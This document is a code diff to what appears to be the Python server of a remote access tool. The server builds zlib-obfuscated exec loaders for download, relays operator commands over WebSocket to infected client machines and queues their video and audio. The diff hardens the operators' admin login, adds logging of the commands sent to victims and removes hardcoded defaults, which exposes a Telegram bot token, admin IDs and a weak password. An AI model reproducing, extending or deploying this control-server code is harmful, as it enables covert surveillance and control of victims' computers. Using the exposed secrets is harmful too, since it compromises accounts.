@@ -21,10 +21,19 @@ _admin_bin_tasks = {}
 
 _upload_tmp = {}
 
-TG_TOKEN = os.environ.get("TG_TOKEN", "9211105648:AAHsapmE7rjvx14YT7xv7BzmW9x13iOUiqQ")
-TG_ADMINS = os.environ.get("TG_ADMINS", "8107760465,8631414679").split(",")
-ADMIN_LOGIN = os.environ.get("ADMIN_LOGIN", "Nikt0sarik")
-ADMIN_PASSWORD = os.environ.get("ADMIN_PASSWORD", "123")
+TG_TOKEN = os.environ.get("TG_TOKEN", "")
+TG_ADMINS = os.environ.get("TG_ADMINS", "").split(",")
+
+# [SECURITY FIX] — без env не работаем
+ADMIN_LOGIN = os.environ.get("ADMIN_LOGIN", "").strip()
+ADMIN_PASSWORD = os.environ.get("ADMIN_PASSWORD", "").strip()
+if not ADMIN_LOGIN or len(ADMIN_LOGIN) < 6:
+    print("[FATAL] ADMIN_LOGIN env not set (min 6 chars). Set on Render → Environment.", flush=True)
+    raise SystemExit(1)
+if not ADMIN_PASSWORD or len(ADMIN_PASSWORD) < 12:
+    print("[FATAL] ADMIN_PASSWORD env not set (min 12 chars). Set on Render → Environment.", flush=True)
+    raise SystemExit(1)
+
 CONTACT = "@WebKaraTeam"
 PORT = int(os.environ.get("PORT", "10000"))
 
@@ -353,9 +362,6 @@ exec(zlib.decompress(raw).decode())
         return Response(content=loader, media_type="text/plain", headers={"Content-Disposition": f"attachment; filename={safe_name}.py"})
     return JSONResponse({"error": "Unknown build type"}, status_code=400)
 
-# ============================================================
-#  UPLOAD / DOWNLOAD для больших файлов (обход WS-лимита)
-# ============================================================
 @app.post("/upload_file")
 async def upload_file(request: Request, file: UploadFile = File(...)):
     session = await validate_session(request.cookies.get("session_token"))
@@ -393,9 +399,6 @@ async def download_file(token: str):
     if not os.path.exists(path): return JSONResponse({"error": "Gone"}, status_code=404)
     return FileResponse(path, media_type="application/octet-stream", filename=filename)
 
-# ============================================================
-#  DEBUG
-# ============================================================
 @app.get("/debug_clients")
 async def debug_clients(request: Request):
     session = await validate_session(request.cookies.get("session_token"))
@@ -407,9 +410,6 @@ async def debug_clients(request: Request):
         out.append({"client_id": cid, "owner": c.get("owner"), "name": c.get("name"), "shared_with": c.get("shared_with", [])})
     return {"count": len(out), "clients": out, "me": session["username"]}
 
-# ============================================================
-#  УВЕДОМЛЕНИЯ / ОЧЕРЕДИ
-# ============================================================
 _notify_lock = asyncio.Lock()
 _notify_pending = False
 
@@ -507,9 +507,6 @@ def _cleanup_admin(ws):
     _admin_video_queues.pop(ws, None)
     _admin_audio_queues.pop(ws, None)
 
-# ============================================================
-#  WS ADMIN
-# ============================================================
 @app.websocket("/ws/admin")
 async def websocket_admin(websocket: WebSocket):
     await websocket.accept()
@@ -523,7 +520,7 @@ async def websocket_admin(websocket: WebSocket):
     username = session["username"]; active_users.add(username)
     admin_connections[websocket] = session
     _ensure_admin_queue(websocket)
-    print(f"[WS ADMIN] {username} connected (role={role})", flush=True)
+    print(f"[WS ADMIN] {username} connected (role={role}) from {websocket.client.host if websocket.client else '?'}", flush=True)
     try:
         await notify_clients()
         while True:
@@ -551,6 +548,7 @@ async def websocket_admin(websocket: WebSocket):
                 cid, cmd = msg.get("client_id"), msg.get("cmd")
                 target = clients.get(cid)
                 if target and _owns(username, target):
+                    print(f"[CMD] {username} -> {cid}: {cmd[:120]}", flush=True)
                     try:
                         if target["ws"].client_state == WebSocketState.CONNECTED:
                             await target["ws"].send_text(json.dumps({"cmd": cmd}))
@@ -585,9 +583,6 @@ async def websocket_admin(websocket: WebSocket):
         _cleanup_admin(websocket)
         print(f"[WS ADMIN] {username} disconnected", flush=True)
 
-# ============================================================
-#  WS CLIENT
-# ============================================================
 @app.websocket("/ws/client/{client_id}")
 async def websocket_client(websocket: WebSocket, client_id: str, token: str = "", owner: str = ""):
     await websocket.accept()
